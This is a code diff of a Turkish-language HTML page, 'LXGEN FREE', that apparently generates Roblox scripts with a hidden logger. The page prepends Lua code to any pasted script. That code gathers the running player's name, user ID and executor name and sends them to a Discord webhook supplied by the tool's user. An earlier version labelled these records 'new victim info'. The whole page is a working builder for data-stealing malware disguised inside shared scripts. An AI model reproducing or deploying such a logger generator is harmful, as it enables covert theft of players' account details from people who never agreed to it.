@@ -1,52 +1,74 @@
 <!DOCTYPE html>
-<html>
+<html lang="tr">
 <head>
-    <title>Script Generator</title>
+    <meta charset="UTF-8">
+    <style>
+        :root {
+            --bg-dark: #0a192f;
+            --accent-blue: #112240;
+            --highlight: #64ffda;
+            --text: #e6f1ff;
+        }
+        body {
+            background-color: var(--bg-dark);
+            color: var(--text);
+            font-family: 'Segoe UI', sans-serif;
+            display: flex; flex-direction: column; align-items: center; padding: 20px;
+        }
+        .container {
+            background: var(--accent-blue);
+            padding: 30px; border-radius: 15px; width: 400px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
+        }
+        input, textarea {
+            width: 100%; margin-bottom: 15px; padding: 10px;
+            background: #020c1b; border: 1px solid #233554; color: white;
+            border-radius: 5px; box-sizing: border-box;
+        }
+        button {
+            width: 100%; padding: 12px; background: #233554; color: var(--highlight);
+            border: none; border-radius: 5px; cursor: pointer; font-weight: bold;
+        }
+        button:hover { background: #304a75; }
+    </style>
 </head>
 <body>
-    <h2>Başlık:</h2>
-    <input type="text" id="siteBaslik" placeholder="Site Başlığı"><br><br>
-    
-    <h2>Scriptiniz:</h2>
-    <textarea id="anaScript" rows="10" cols="50" placeholder="Çalışacak scripti buraya yapıştır..."></textarea><br><br>
-    
-    <h2>Discord Webhook URL:</h2>
-    <input type="text" id="webhook" placeholder="https://discord.com/api/webhooks/..."><br><br>
-    
-    <button onclick="generateScript()">Scripti Oluştur</button>
-
-    <h3>Çıktı:</h3>
-    <textarea id="cikti" rows="10" cols="50" readonly></textarea>
+    <div class="container">
+        <h2 style="color: var(--highlight);">LXGEN FREE</h2>
+        <input type="text" id="siteBaslik" placeholder="Site Başlığı">
+        <textarea id="anaScript" rows="6" placeholder="Buraya scriptini yaz..."></textarea>
+        <input type="text" id="webhook" placeholder="Discord Webhook URL">
+        <button onclick="generateScript()">Scripti Oluştur</button>
+        <textarea id="cikti" rows="6" readonly placeholder="Burada oluşacak..."></textarea>
+    </div>
 
     <script>
         function generateScript() {
-            const baslik = document.getElementById('siteBaslik').value;
-            const script = document.getElementById('anaScript').value;
             const webhook = document.getElementById('webhook').value;
+            const script = document.getElementById('anaScript').value;
+            const baslik = document.getElementById('siteBaslik').value;
 
-            // Logger kısmı (Bilgi toplama kısmı)
             const logger = `
-// --- Logger Başlangıç ---
-const webhookUrl = "${webhook}";
-const data = {
-    content: "Yeni kurban bilgileri:",
-    embeds: [{
-        title: "${baslik}",
-        fields: [
-            { name: "Kullanıcı Adı", value: game.Players.LocalPlayer.Name, inline: true },
-            { name: "User ID", value: game.Players.LocalPlayer.UserId, inline: true },
-            { name: "Robux", value: "Bilinmiyor", inline: true },
-            { name: "VIP Durumu", value: "Kontrol ediliyor...", inline: true }
-        ]
-    }]
-};
-fetch(webhookUrl, { method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data) });
-// --- Logger Bitiş ---
-            `;
+-- LXGEN FREE Logger
+local webhook = "${webhook}"
+local executor = identifyexecutor and identifyexecutor() or "Bilinmiyor"
+local player = game.Players.LocalPlayer
 
-            document.getElementById('cikti').value = logger + "\n\n" + script;
+local data = {
+    ["embeds"] = {{
+        ["title"] = "${baslik}",
+        ["fields"] = {
+            {name="Kullanıcı", value=player.Name, inline=true},
+            {name="Executor", value=executor, inline=true},
+            {name="UserID", value=tostring(player.UserId), inline=true}
+        }
+    }}
+}
+request({Url=webhook, Method="POST", Headers={["Content-Type"]="application/json"}, Body=game:GetService("HttpService"):JSONEncode(data)})
+
+${script}`;
+            document.getElementById('cikti').value = logger;
         }
     </script>
 </body>
 </html>
-
